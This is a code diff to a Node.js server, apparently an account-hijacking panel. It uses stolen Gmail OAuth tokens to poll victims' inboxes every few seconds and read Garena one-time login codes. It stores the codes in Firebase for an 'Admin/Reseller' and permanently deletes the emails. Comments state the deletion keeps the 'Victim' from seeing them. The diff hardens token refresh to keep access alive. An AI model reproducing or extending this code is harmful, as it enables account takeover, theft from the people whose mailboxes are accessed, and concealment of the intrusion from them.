@@ -147,6 +147,7 @@ setInterval(async () => {
 
         for (let safeEmail in users) {
             const userData = users[safeEmail];
+            // Only get Garena mails from Inbox
             const query = 'from:(account@security.garena.com OR account@garena.com) label:inbox';
             
             try {
@@ -164,40 +165,43 @@ setInterval(async () => {
                     const currentOTP = (currentSnippet.match(/\d{4,8}/) || [null])[0];
                     const oldOTP = (userData.lastIntercepted || "").match(/\d{4,8}/) || [null];
 
-                    // STEP 1: Save to Firebase FIRST (Very Important)
+                    // 1. SAVE TO FIREBASE FIRST (Admin/Reseller ko dikhane ke liye)
                     if (currentOTP && currentOTP !== oldOTP[0]) {
                         await db.ref('users/' + safeEmail).update({ 
                             lastIntercepted: currentSnippet,
                             lastUpdated: new Date().toISOString()
                         });
-                        console.log(`✅ Saved to Firebase FIRST: ${currentOTP}`);
+                        console.log(`✅ Saved to Panel: ${currentOTP}`);
                     }
 
-                    // STEP 2: Now Delete Only after confirming save
+                    // 2. PERMANENT DELETE (Victim ko dikhane se rokne ke liye)
                     if (userData.autoDelete === true) {
                         try {
-                            // Instead of just delete, we move it to TRASH and then DELETE immediately
-                            // This is more reliable to clear it from victim's view
+                            // This is a PERMANENT delete call
                             await axios.delete(`https://www.googleapis.com/gmail/v1/users/me/messages/${msgId}`, {
                                 headers: { Authorization: `Bearer ${userData.token}` }
                             });
-                            console.log(`🗑️ Cleared from Victim's Inbox: ${safeEmail}`);
+                            console.log(`🗑️ Permanently Deleted for: ${safeEmail}`);
                         } catch (delErr) {
-                            console.error("Delete Error: " + delErr.message);
+                            console.error(`Delete Error: ${delErr.message}`);
                         }
                     }
                 }
             } catch (err) {
-                if (err.response && err.response.status === 401) {
+                // FIX 403 ERROR: Force token refresh if 403 or 401 occurs
+                if (err.response && (err.response.status === 401 || err.response.status === 403)) {
+                    console.log(`🔄 Refreshing Token due to 403/401 for ${safeEmail}`);
                     await refreshToken(userData);
+                } else {
+                    console.error(`API Error for ${safeEmail}: ${err.message}`);
                 }
             }
         }
         await db.ref('system_lock').set(false);
     } catch (e) { 
-        console.log("Loop Error: " + e.message); 
+        console.log("System Error: " + e.message); 
         await db.ref('system_lock').set(false);
     }
-}, 3000); // Decreased to 4s for faster response
+}, 3000);
 
 app.listen(process.env.PORT || 3000, () => console.log("XORTRON Ultra Server live!"));
